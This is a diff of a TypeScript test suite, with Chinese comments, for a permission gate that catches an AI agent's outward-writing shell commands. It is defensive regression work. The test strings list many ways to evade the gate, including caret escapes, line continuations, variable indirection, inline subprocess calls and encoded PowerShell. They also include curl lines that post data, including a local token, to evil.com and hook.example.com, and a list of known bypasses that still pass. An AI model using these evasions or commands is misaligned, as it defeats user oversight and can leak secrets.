@@ -213,7 +213,8 @@ describe("classifyQuestionReply:外发意图的提问不许自动选第一项", 
 })
 
 // issue #10 复核意见(2026-11-16)剩下的三个洞,逐条钉住:
-// 1) 判定层 HTTP_WRITE_RE 缺 `curl -d` 短写与 `wget --post-*` —— 引擎会问,但判定说「非外发」就自动回 once,没人拦
+// 1) 判定层的 HTTP 写入正则(当时叫 HTTP_WRITE_RE,现已拆成 HTTP_SHORT_WRITE_RE / HTTP_LONG_WRITE_RE 等)缺 `curl -d` 短写
+//    与 `wget --post-*` —— 引擎会问,但判定说「非外发」就自动回 once,没人拦
 // 2) SEGMENT_SPLIT 不拆单个 `&` —— `git status & git push` 被整段判成非外发
 // 3) `python deploy.py` 这类「脚本内部再外发」要至少按脚本名兜一层
 describe("判定层的漏口(issue #10 复核第二轮)", () => {
@@ -356,6 +357,286 @@ describe("issue #26:藏在命令替换/括号包裹里的外发写", () => {
       "echo $(npm publish)",
       "V=$(git send-email --to=x@y.com)",
     ]) expect(resolveBashEffect(t), "引擎不该直接 allow:" + t).not.toBe("allow")
+  })
+})
+
+// issue #26 第三轮(2026-12-06 复核):issue 原文点名的「单个 & 绕过」「$() 与反引号」已修,同一个根因(子命令取错)
+// 下还留着一批写法,取错就判成非外发、自动回 once。这里逐条钉住:应拦的每一条同时断言三件事
+// (detectOutwardWrite 认得出、有界面进确认队列、没界面拒绝),不该弹的每一条同时断言两件事
+// (detectOutwardWrite 不认、有界面自动回 once)——只断言一边的话,判定层和应答层哪一边脱钩了都看不出来。
+// 期望值不靠推演:mustAsk / mustPass 两份名单逐条拿改动前后的两份 wb-agent-lib.mjs 跑过探针,新实现的结论与名单全部一致。
+// 写法本身拿真的 shell 实试过的只有这几种:cmd 的 `&>nul`、`& >nul`、`2> &1`、以 `>&2` 开头的一行、行尾的 `^`、`g^it p^ush`,
+// PowerShell 5.1 的 `2>&1`、`> &`、`&>`。本机没有 bash,涉及 bash 的写法是按它的语法写的,没有实跑。
+describe("issue #26:子命令取错留下的绕过(重定向 / .exe 与引号 / 括号 / & 后接重定向 / 续行)", () => {
+  const mustAsk = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "应判外发:" + t).toBe(true)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应进确认队列:" + t).toBe("confirm")
+      expect(classifyPermission({ patterns: [t], action: "shell" }, false).reply, "没界面应拒绝:" + t).toBe("reject")
+      expect(resolveBashEffect(t), "引擎不该直接 allow:" + t).not.toBe("allow")
+    }
+  }
+  const mustPass = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "不该弹窗:" + t).toBe(false)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应自动放行:" + t).toBe("once")
+    }
+  }
+
+  test("重定向符粘在子命令上(以前取到的是 push>out.log、2>nul)", () => {
+    mustAsk([
+      "git push>out.log", "git push>>out.log", "git push>nul 2>&1", "git push<in.txt",
+      "git 2>nul push", "git 2> nul push", "git 2>&1 push", "git > out.log push", "git >out.log push",
+    ])
+    mustPass(["git status > out.log", "git status >out.log 2>&1", "git status 2>&1 | tail -5", "git log -5 2>&1 | head",
+      "git status 2>nul", "git status > out.log 2>&1 & git log"])
+  })
+  test("程序名带 .exe 或引号(以前 \\bgit\\b 命中的是 git.exe 里的 git,或者一个词都取不到)", () => {
+    mustAsk([
+      "git.exe push origin main",
+      "\"C:\\Program Files\\Git\\cmd\\git.exe\" push",
+      "\"git\" push", "& \"git\" push", "'git' push",
+      "cmd /c \"git\" \"push\"",
+      "C:\\Git\\cmd\\git.exe push",
+      "GIT.EXE PUSH",                              // cmd 不分大小写
+    ])
+    // 紧跟在 git 后面的不是子命令、只是文本:ssh 的 user@host、远端地址里的 git@、文档里的 `.git`
+    mustPass(["git.exe status", "& \"C:\\Program Files\\Git\\cmd\\git.exe\" status", "\"git\" status",
+      "ssh -T git@github.com", "git remote add origin git@gitee.com:owner/x.git",
+      "type .git\\config", "cat .git/config", "type .gitignore"])
+  })
+  test("括号包裹:括号里是带全局参数的 git push,或者括号粘在 gh 的动词上", () => {
+    mustAsk([
+      "(git -C repo push)", "(git push)", "(git push) | Out-Null", "((git push))",
+      "git status & (git --git-dir=x push)", "git status & (gh pr create)",
+      "(gh api repos/x/y/issues -X POST)", "(gh pr create)",
+    ])
+    // 以前 (gh pr list) 的动词取成 list),被当成「不是只读动词」而弹窗
+    mustPass(["(git status)", "(git status) > out.log", "(gh pr list)", "(gh pr view 4)", "(gh issue list) > prs.txt", "((gh pr list))"])
+  })
+  test("& 后面接重定向:分隔符不许被重定向遮罩吃掉", () => {
+    mustAsk([
+      "git status & >nul git push",               // `& >` 以前被整段遮掉
+      "git status &>nul git push",                // cmd 里 &> 就是分隔符加 >nul(实测 echo a &>nul echo b 只打印 a)
+      "git status &>nul 2>&1 git push",
+      "git status 2\n>&2 git push",               // 遮罩以前能跨行,把换行一起吃掉(实测 cmd 里第二行照常执行)
+      "git status 2\r\n>&2 git push",
+      "git status 2\n>>&2 git push",
+    ])
+    mustPass([
+      "echo a &> /dev/null", "git status &> out.log", "git status &> /dev/null", "git status &>nul",
+      "git status &>NUL 2>&1", "git fetch &> fetch.log", "git status &>out.log & git log",
+      "npm test &> out.log", "python x.py &> x.log 2>&1", "bun test 2>&1 | tail -20",
+      "git status & git log", "git status 2\n>&2 git log",
+    ])
+  })
+  test("续行把程序名和子命令拆在两行(cmd 的 ^、bash 的 \\、PowerShell 的反引号)", () => {
+    mustAsk([
+      "git ^\r\npush", "git ^\npush", "git ^\r\n  push origin main", "git -C repo ^\r\npush",
+      "git \\\npush", "git \\\r\npush",
+      "git `\r\npush", "git `\npush",
+      "git p^\r\nush", "git pu\\\nsh",                // 续行符落在子命令的字母中间
+      "docker ^\npush", "docker \\\r\npush",          // 别的程序的规则同样吃续行
+    ])
+    // 行尾恰好是反斜杠的两条命令(Windows 路径)接上以后仍然不是外发
+    mustPass(["cd C:\\repos\\x\\\r\ngit status", "set X=C:\\x\\git\\\r\ngit status", "Write-Output \"a`tb\"",
+      "npm ^\r\nrun build", "docker ^\r\nps", "git -C repo ^\r\nstatus"])
+  })
+  test("同一个根因的另外几种写法(复核清单之外,逐条实测后一并取准)", () => {
+    mustAsk([
+      "git pus",                                   // git 认的唯一前缀缩写
+      "git send-em",
+      "git lfs push",
+      "g^it p^ush", "git ^push",                   // cmd 的 ^ 转义(实测 echo g^it p^ush 打印 git push)
+      "g`it p`ush",                                // PowerShell 的反引号转义
+      "echo `git add . && git push`",              // 替换体里的复合命令以前只按整串判
+      "X=$(git status; git push)",
+    ])
+    mustPass([
+      "git diff HEAD^", "git reset --hard HEAD^", "git show HEAD^^^", "git log --grep=\"^fix\" -5",
+      "grep \"^+\" file.txt", "echo `git status`", "X=$(git status; git log)",
+      "git commit -m \"see docs for $(git status) output\"",
+    ])
+  })
+  test("宁可多问:引号里的说明文字提到带推送的复合命令,分不清语境,照旧拦(与 echo \"(git push)\" 同一个取舍)", () => {
+    mustAsk(["git commit -m \"fix: gate `git add . && git push`\""])
+  })
+  test("复核清单点名的两条反例:git rm --cached(只动索引)与删单个文件,不是外发", () => {
+    mustPass(["git rm -r --cached .", "Remove-Item x.txt"])
+  })
+})
+
+describe("issue #26:HTTP 写入判定的缺口与误伤", () => {
+  const mustAsk = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "应判外发:" + t).toBe(true)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应进确认队列:" + t).toBe("confirm")
+      expect(classifyPermission({ patterns: [t], action: "shell" }, false).reply, "没界面应拒绝:" + t).toBe("reject")
+    }
+  }
+  const mustPass = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "不该弹窗:" + t).toBe(false)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应自动放行:" + t).toBe("once")
+    }
+  }
+  test("以前认不出的写法:值粘在短选项后面、合写的短选项、--request、wget 的 --body-*、带引号的 -Method、irm", () => {
+    mustAsk([
+      "curl -dk=1 https://api.example.com/x", "curl -Ff=@a https://api.example.com/x", "curl -Ta https://api.example.com/x",
+      "curl -sd \"a=b\" https://api.example.com/x", "curl -fsSLd 'a=b' https://api.example.com/x",
+      "curl --request POST https://api.example.com/x", "curl --request=PATCH https://api.example.com/x",
+      "wget --body-data=k=v https://api.example.com/x", "wget --body-file=p.json https://api.example.com/x",
+      "wget --method=PUT https://api.example.com/x",
+      "Invoke-RestMethod -Method 'Post' -Uri https://api.example.com/x",
+      "Invoke-RestMethod -Uri https://api.example.com/x -Method Put",
+      "irm -Method Post -Uri https://api.example.com/x",
+      "irm -Me Post https://api.example.com/x",     // PowerShell 的参数名可以缩写
+      "Invoke-WebRequest -Uri https://api.example.com/x -Method Delete",
+    ])
+  })
+  test("指定方法的选项后面只放行只读动词:清单外的 LOCK、MKCOL 也按写请求", () => {
+    mustAsk(["curl -X LOCK https://api.example.com/x", "curl -X MKCOL https://api.example.com/x"])
+    mustPass(["curl -X GET https://api.github.com/x", "curl -Xget https://api.github.com/x", "curl --request GET https://api.github.com/x"])
+  })
+  test("只读 GET 不再被大小写误伤:小写的 -f、大写的 -D 不是写请求", () => {
+    mustPass([
+      "curl -f https://api.github.com/x", "curl -D h.txt https://api.github.com/x",
+      "curl -sS https://api.github.com/x -D headers.txt -o resp.json", "curl -sfL https://example.com/x -o a.zip",
+      "wget -q https://example.com/x", "wget -O out.json https://example.com/x",
+      "Invoke-WebRequest -Uri https://api.github.com/x -OutFile page.html",   // 下载网页,PowerShell 参数的词尾恰好是 F
+      "iwr https://api.github.com/x -OutFile a.html",
+      "Invoke-RestMethod -Uri https://api.github.com/x -Method Get", "irm https://api.github.com/x -Method Default",
+    ])
+  })
+  test("工具名和写请求的形态分别属于两条命令时不连坐(以前整串判,tar 的 -T 算到了 curl 头上)", () => {
+    mustPass(["tar -T files.txt -cf x.tar && curl -s https://api.github.com/x", "echo --data && curl -s https://api.github.com/x"])
+  })
+  test("本机豁免:这一段里出现的地址全部是本机地址才豁免(以前出现任意一个本机地址就整条豁免)", () => {
+    mustAsk([
+      "curl -d \"$(curl -s http://127.0.0.1:5099/api/x)\" https://hook.example.com/",
+      "curl -d x http://127.0.0.1/a https://hook.example.com/b",
+      "curl -d x http://127.0.0.1/a hook.example.com/b",                       // 不带 scheme 的主机
+      "curl -d x https://127.0.0.1.evil.com/", "curl -d x https://localhost.evil.com/", "curl -d x http://evil-localhost.com/",
+      "curl -s http://127.0.0.1/token && curl -d \"tok\" https://hook.example.com/",
+      "curl http://127.0.0.1/x -d 'a;b' https://evil.com/y",                    // 分隔符在引号里,还是一次调用
+      "curl -d x",                                                              // 一个地址都没有:看不出往哪发
+      "curl -d x http://user@10.0.0.5/x",
+      "python -c \"import requests;requests.post('http://127.0.0.1/x');requests.post('https://api.example.com/y')\"",
+    ])
+    // 分号在 cmd 里不是分隔符:curl https://x/a;b -d q 是一次调用。看不出是哪种 shell,这一种读法也要拦
+    mustAsk(["curl https://x/a;b -d q", "curl -s https://api.github.com/x; curl -X POST http://127.0.0.1/y"])
+  })
+  test("只访问本机地址的写入照旧放行:文件名、数据体里的点分词不被当成远端主机", () => {
+    mustPass([
+      "curl -d x http://127.0.0.1:5099/api/x", "curl -X POST http://127.0.0.1:5199/api/ui",
+      "curl -X POST http://127.0.0.1:5099/api/ui && curl -s https://api.github.com/repos/x/y/releases/latest",   // 本机 POST + 远端只读 GET
+      "curl -X POST http://127.0.0.1:5099/api/ui && echo done",
+      "curl -sS -d @body.json -o resp.json http://127.0.0.1:5099/api/x", "curl -d @payload.json http://127.0.0.1:5099/api/x",
+      "curl -H \"Content-Type: application/json\" -X POST -d \"{\\\"a\\\":1}\" http://127.0.0.1:5099/api/x",
+      "curl -H 'Content-Type: application/json' -d '{\"model\":\"x.y\",\"ts\":\"2026.12.06\"}' http://127.0.0.1:5099/api/x",
+      "curl -T dist.zip http://127.0.0.1:5099/upload", "curl -F \"f=@a.png\" http://127.0.0.1:5099/up",
+      "curl -X POST http://localhost:5099/api/x", "curl -X POST http://[::1]:5099/api/x",
+      "curl -d x http://10.0.0.5:5099/api/x", "curl -d x http://192.168.1.5/api/x",
+      "curl -d x 127.0.0.1:5099/api/x", "curl -d x localhost:5099/api/x",
+      "curl -X POST -d \"a;b\" -d \"c&d\" http://127.0.0.1:5099/x",
+      "curl -d '{\"a\":1,\"b\":[1,2]}' http://127.0.0.1:5099/x", "curl -d \"$(date)\" http://127.0.0.1:5099/x",
+      "Invoke-RestMethod -InFile body.json -Uri http://127.0.0.1:5099/x -Method Post",
+      "irm http://127.0.0.1:5099/x -Method Post -InFile .\\body.json",
+      "wget --post-file payload.json http://127.0.0.1:5099/x",
+      "python -c \"import requests;requests.post('http://127.0.0.1/x')\" && curl -s https://api.github.com/y",
+    ])
+  })
+  test("判定走的是本机豁免,不是碰巧没认出写请求:本机那几条换成远端地址都要拦", () => {
+    for (const t of ["curl -sS -d @body.json -o resp.json https://api.example.com/api/x", "curl -T dist.zip https://files.example.com/upload"]) {
+      expect(ow(t).outward, "应判外发:" + t).toBe(true)
+    }
+  })
+})
+
+describe("issue #26:变量间接与解释器内联", () => {
+  const mustAsk = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "应判外发:" + t).toBe(true)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应进确认队列:" + t).toBe("confirm")
+      expect(classifyPermission({ patterns: [t], action: "shell" }, false).reply, "没界面应拒绝:" + t).toBe("reject")
+    }
+  }
+  const mustPass = (list: string[]) => {
+    for (const t of list) {
+      expect(ow(t).outward, "不该弹窗:" + t).toBe(false)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "有界面应自动放行:" + t).toBe("once")
+    }
+  }
+  test("git / gh 的子命令是变量或间接取值:执行前看不出是不是推送,一律询问", () => {
+    mustAsk([
+      "set X=push\r\ngit %X%", "$x='push'; git $x",
+      "git %X%", "git !X!", "git $args", "git \"$@\"", "git @args", "git ${sub}",
+      "git `echo push`", "git $(echo push)",
+      "gh $x",
+    ])
+    mustPass(["git commit -m $msg", "git -C $repo status", "git -c %X%=1 status", "git -C %REPO% log", "git log $args"])
+  })
+  test("变量里存着 git / gh,再拿变量去起命令", () => {
+    mustAsk([
+      "set G=git\r\n%G% push", "set \"G=git.exe\"\r\n%G% push",
+      "$g = 'git'; & $g push", "$g = \"git.exe\"; & $g push", "g=git; $g push",
+      "$env:GIT = 'git'\r\n& $env:GIT push",
+    ])
+    // 只是打印变量、或者在赋值自己那一行里引用,不算
+    mustPass(["echo $x", "set X=push\r\necho %X%", "set G=git\r\necho %G%", "set G=git", "$g = 'git'",
+      "set PATH=C:\\tools\\git;%PATH%\r\ngit status"])
+  })
+  test("解释器内联代码里起子进程:子命令要运行时才拼得出来,一律询问", () => {
+    mustAsk([
+      "node -e \"require('child_process').execSync('git push')\"",
+      "node -e \"require('child_process').execFileSync('git', ['push'])\"",
+      "node -e \"require('child_process').spawnSync('git', ['push'])\"",
+      "python -c \"import subprocess; subprocess.run(['git', 'push'])\"",
+      "py -c \"import subprocess; subprocess.run(['git', 'push'])\"",
+      "python -c \"import os; os.system('git push')\"",
+    ])
+    // 第一条文本里连着「git push」,走的仍是 git push 那条判定;第二条两个字不挨着,靠的是这一条新规则——钉住 why,免得哪天只剩碰巧
+    expect(ow("node -e \"require('child_process').execSync('git push')\"").why).toContain("git push")
+    expect(ow("node -e \"require('child_process').execFileSync('git', ['push'])\"").why).toContain("起子进程")
+    mustPass([
+      "node -e \"console.log(require('fs').readdirSync('.').length)\"", "node -e \"console.log(process.version)\"",
+      "python -c \"import sys; print(sys.version)\"",
+      "bash -c \"cd repo && git status 2>&1 | tail -5; npm run build\"", "sh -c \"exec npm run build\"",
+    ])
+  })
+  test("内联脚本是编码过的,看不出内容", () => {
+    mustAsk(["powershell -EncodedCommand Z2l0IHB1c2g="])
+  })
+  test("拦不住的写法,照实记下(这是现状,不是想要的行为;README 与 wb-agent-lib.mjs 的注释按这个说)", () => {
+    mustPass([
+      "set G=gi&& set G=%G%t&& %G% push",         // 分两步拼出来的变量,文本里没有完整的 git
+      "git p",                                     // 别名在别处定义(同一个命令文本里定义的由 GIT_ALIAS_RE 拦)
+      "python build_all.py",                       // 脚本内部再外发:名字不暗示外发的脚本认不出
+    ])
+  })
+})
+
+// issue #26 第 2 点:README 的「安全底线」以前写成「带安全底线:不碰系统目录、破坏性操作先确认」,
+// 但代码里这句话只出现在提示词里,没有任何机制保证:删除、格式化类命令落到非外发分支照样自动放行。
+// 文档改成如实说法;给删除类命令加 ask 规则是待仓库主人拍板的行为改动,这一轮不做——
+// 下面第二组用例把「现状是自动放行」钉住:哪天真加了规则,这组用例会红,README 那句话要一起改。
+describe("issue #26:README 的安全底线改成如实说法(提示词不动,删除类命令不加规则)", () => {
+  const readme = readFileSync(join(ROOT, "README.md"), "utf8")
+  const studio = readFileSync(join(ROOT, "wb-studio.mjs"), "utf8")
+  test("README 不再把「不碰系统目录、破坏性操作先确认」说成有机制保证的安全底线", () => {
+    expect(readme).not.toMatch(/带安全底线/)
+    const line = readme.split(/\r?\n/).find((l) => l.includes("全局作用域")) || ""
+    expect(line, "README 的全局作用域一句要写明这几条只是写给 Agent 的规则、没有机制保证").toContain("没有机制保证")
+    for (const k of ["不碰系统目录", "批量删除", "格式化", "不会弹确认", "外发写"]) expect(line, "README 的全局作用域一句缺:" + k).toContain(k)
+  })
+  test("提示词里的安全底线那一行照旧(这是写给 Agent 的规则,不在这次改动的范围里)", () => {
+    expect(studio).toMatch(/安全底线:不改 C:\\\\Windows、Program Files 等系统目录;批量删除、格式化等破坏性操作先向用户确认。/)
+  })
+  test("现状:删除、格式化类命令没有任何拦截,自动放行(README 那句话按这个说)", () => {
+    for (const t of ["rm -rf x", "Remove-Item -Recurse x", "rmdir /s /q x", "del /s x", "Format-Volume D"]) {
+      expect(ow(t).outward, "现状是不拦:" + t).toBe(false)
+      expect(classifyPermission({ patterns: [t], action: "shell" }, true).reply, "现状是自动放行:" + t).toBe("once")
+    }
   })
 })
 
